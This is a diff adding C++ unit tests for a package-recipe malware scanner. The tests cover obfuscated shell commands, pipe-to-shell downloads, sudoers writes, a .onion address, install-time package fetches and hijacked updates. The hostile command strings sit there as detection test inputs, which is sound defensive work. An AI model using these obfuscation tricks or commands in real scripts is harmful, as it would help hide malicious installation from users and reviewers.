@@ -7,6 +7,8 @@
 #include <QTemporaryDir>
 #include <QTest>
 
+#include <algorithm>
+
 using namespace Qt::StringLiterals;
 
 using pkgscan::Severity;
@@ -118,6 +120,29 @@ class TestPkgscan : public QObject {
         QTest::newRow("sudoers") << "echo x >> /etc/sudoers" << "root-access";
         QTest::newRow("home") << "cp x \"$HOME/.local/bin/x\"" << "home";
         QTest::newRow("base64 blob") << QStringLiteral("echo %1 > x").arg(QStringLiteral("QmFzZTY0IGJsb2Igd2l0aCBtaXhlZCBjYXNl").repeated(6)) << "encoded-blob";
+        QTest::newRow("npm by name") << "npm install --cache \"$srcdir/npm\" minimist" << "package-fetch";
+        QTest::newRow("npm by scoped name") << "npm i -g @scope/tool@1.2" << "package-fetch";
+        QTest::newRow("bun") << "cd /tmp && bun add left-pad" << "package-fetch";
+        QTest::newRow("pip by name") << "python -m pip install requests==2" << "package-fetch";
+        QTest::newRow("npm of the project") << "npm ci --ignore-scripts && npm install --loglevel error && npm run build" << "";
+        QTest::newRow("tools of the project") << "npx electron-builder --linux dir && pnpm exec tsc && pnpm install --filter app" << "";
+        QTest::newRow("npm from a file") << "npm install -g --prefix \"$pkgdir/usr\" \"$srcdir/x-$pkgver.tgz\"" << "";
+        QTest::newRow("pip from a file") << "pip install --no-deps --root=\"$pkgdir\" dist/x.whl" << "";
+        QTest::newRow("pip without index") << "pip install --no-index --find-links dist x" << "";
+        QTest::newRow("cargo from a folder") << "cargo install --locked --root \"$pkgdir/usr\" --path crates/x" << "";
+        QTest::newRow("known malware") << "npm install atomic-lockfile minimist chalk" << "known-malware";
+        QTest::newRow("name that only contains it") << "cp my-js-digest-tool x" << "";
+        QTest::newRow("quoted letters") << "'b''u''n' add nextfile-js" << "hidden-command";
+        QTest::newRow("quoted letters, malware") << "'b''u''n' add next''file-js" << "package-fetch";
+        QTest::newRow("empty quotes and IFS") << "b''u''n${IFS}add${IFS}left-pad" << "package-fetch";
+        QTest::newRow("escaped letters") << "$'\\x62\\x75\\x6e' add left-pad" << "package-fetch";
+        QTest::newRow("octal letters") << "$'\\143\\165\\162\\154' https://example.org/p | sh" << "pipe-to-shell";
+        QTest::newRow("backslashes") << "cu\\rl https://example.org/p | b\\ash" << "pipe-to-shell";
+        QTest::newRow("line break quoting") << "IFS=$'\\n' read -r line; printf $'\\033[1mx\\n'" << "";
+        QTest::newRow("keeps IFS") << "_old=$IFS; IFS=:; IFS=\"$_old\"" << "";
+        QTest::newRow("quotes inside sed") << "sed -i 's/'\\''npm'\\''/x/; s/\\bsh\\b/y/' \"file\"" << "";
+        QTest::newRow("command from variables") << "$_a$_b add left-pad" << "computed-command";
+        QTest::newRow("tor") << "x=\"$(printf olrh4mibs62l6kkuvvjyc5lrercqg5tz543r4lsw3o6mh5qb7g7sneid.onion)\"" << "hidden-service";
         QTest::newRow("sha512 is not a blob") << QStringLiteral("echo %1").arg(QStringLiteral("0123456789abcdef").repeated(12)) << "";
     }
 
@@ -135,6 +160,82 @@ class TestPkgscan : public QObject {
         } else {
             QVERIFY2(serious.contains(expected), qPrintable(serious.join(u',')));
         }
+    }
+
+    void variablesAsCommand() {
+        const auto found = ids(pkgscan::scanPkgbuild(u"pkgname=x\n_tool=npm\n_what=left-pad\nbuild() {\n  $_tool install $_what\n}\n"_s).findings);
+        QVERIFY2(found.contains(u"package-fetch"_s), qPrintable(found.join(u' ')));
+    }
+
+    void rootScripts() {
+        const auto severity = [](const QString& text, const QString& file) {
+            const auto findings = pkgscan::scanScript(text, file);
+            const auto found    = std::ranges::find(findings, u"package-fetch"_s, &pkgscan::Finding::id);
+            return found == findings.end() ? QString() : pkgscan::severityName(found->severity);
+        };
+        QCOMPARE(severity(u"post_install() {\n  npm install yargs >/dev/null 2>&1 || true\n}\n"_s, u"x-deps.install"_s), u"danger"_s);
+        QCOMPARE(severity(u"post_install() { cd /tmp && 'b''u''n' add yargs; }\n"_s, u"x.install"_s), u"danger"_s);
+        QCOMPARE(severity(u"[Action]\nWhen = PostTransaction\nExec = /usr/bin/npm install yargs\n"_s, u"x.hook"_s), u"danger"_s);
+        QCOMPARE(severity(u"[Action]\nExec = /bin/sh -c 'bun add yargs'\n"_s, u"x.hook"_s), u"danger"_s);
+        QCOMPARE(severity(u"npx yargs\n"_s, u"start.sh"_s), u"warning"_s);
+        QCOMPARE(severity(u"post_install() {\n  echo 'Run npm install yargs yourself'\n}\n"_s, u"x.install"_s), QString());
+    }
+
+    void hijackedUpdate() {
+        QTemporaryDir older;
+        QTemporaryDir newer;
+        const auto write = [](const QTemporaryDir& dir, const QString& name, const QByteArray& text) {
+            QFile file(dir.filePath(name));
+            QVERIFY(file.open(QIODevice::WriteOnly));
+            file.write(text);
+        };
+        const auto before = u"pkgname=x\npkgver=1\ndepends=('glibc>=2')\nvalidpgpkeys=(AB)\nsource=(\"https://github.com/owner/x/a-$pkgver.tar.gz\")\nsha256sums=(SKIP)\n"
+                            "build() {\n  curl -O https://example.org/data\n}\n"_s;
+        auto after = before;
+        after.replace(u"pkgver=1"_s, u"pkgver=2\ninstall=x-deps.install"_s).replace(u"'glibc>=2'"_s, u"'glibc>=3' npm"_s);
+        after.replace(u"com/owner"_s, u"com/mallory"_s).replace(u"(AB)"_s, u"(CD)"_s);
+        write(newer, u"x-deps.install"_s, "post_install() {\n  npm install yargs\n}\n");
+        write(newer, u"helper"_s, "\x7f" "ELF\x02");
+
+        const auto old = pkgscan::readRecipe(QDir(older.path()), before);
+        auto now       = pkgscan::readRecipe(QDir(newer.path()), after);
+        const auto found = ids(pkgscan::compareRecipes(old, now));
+        QCOMPARE(found, (QStringList{u"new-root-script"_s, u"new-origin"_s, u"changed-keys"_s, u"new-package-manager"_s}));
+        QCOMPARE(now.analysis.findings.first().id, u"package-fetch"_s);
+        const auto fresh = [&now](const QString& id) {
+            const auto one = std::ranges::find(now.analysis.findings, id, &pkgscan::Finding::id);
+            return one != now.analysis.findings.end() && one->fresh;
+        };
+        QVERIFY(fresh(u"package-fetch"_s));
+        QVERIFY(fresh(u"bundled-program"_s));
+        QVERIFY(!fresh(u"download"_s));
+
+        // a new version alone is nothing to look at
+        auto bumped = pkgscan::readRecipe(QDir(older.path()), QString(before).replace(u"pkgver=1"_s, u"pkgver=2"_s));
+        QCOMPARE(pkgscan::compareRecipes(old, bumped), QList<pkgscan::Finding>());
+        QVERIFY(!std::ranges::any_of(bumped.analysis.findings, &pkgscan::Finding::fresh));
+    }
+
+    void handover() {
+        QVERIFY(pkgscan::scanHandover(u"alice"_s, u"alice"_s, true).isEmpty());
+        QVERIFY(pkgscan::scanHandover(u"alice"_s, {}, true).isEmpty());  // reported as orphaned
+        QCOMPARE(pkgscan::scanHandover(u"alice"_s, u"mallory"_s, false).first().severity, Severity::Warning);
+        QCOMPARE(pkgscan::scanHandover({}, u"mallory"_s, true).first().severity, Severity::Danger);
+
+        const QStringList alice{u"alice"_s, u"1-1"_s};
+        QCOMPARE(pkgscan::maintainerRecord({}, u"1-1"_s, u"alice"_s, false), alice);
+        QCOMPARE(pkgscan::maintainerRecord({}, u"1-1"_s, u"mallory"_s, true), QStringList());
+        QCOMPARE(pkgscan::maintainerRecord(alice, u"1-1"_s, u"mallory"_s, true), alice);
+        QCOMPARE(pkgscan::maintainerRecord(alice, u"1-1"_s, u"mallory"_s, false), alice);
+        QCOMPARE(pkgscan::maintainerRecord(alice, u"2-1"_s, u"bob"_s, false), (QStringList{u"bob"_s, u"2-1"_s}));
+    }
+
+    void committers() {
+        const auto before = u"Alice\talice@example.org\nAlice\talice@example.org\n"_s;
+        QVERIFY(pkgscan::scanCommitters(before, u"alice\tAlice@example.org\n").isEmpty());
+        QCOMPARE(ids(pkgscan::scanCommitters(before, u"Alice\tm@example.net\nAlice\tm@example.net\n")), QStringList{u"changed-address"_s});
+        QCOMPARE(ids(pkgscan::scanCommitters(before, u"Bob\tbob@example.net\n")), QStringList{u"new-committer"_s});
+        QVERIFY(pkgscan::scanCommitters({}, u"Bob\tbob@example.net\n").isEmpty());
     }
 
     void codeBehindAssignments_data() {
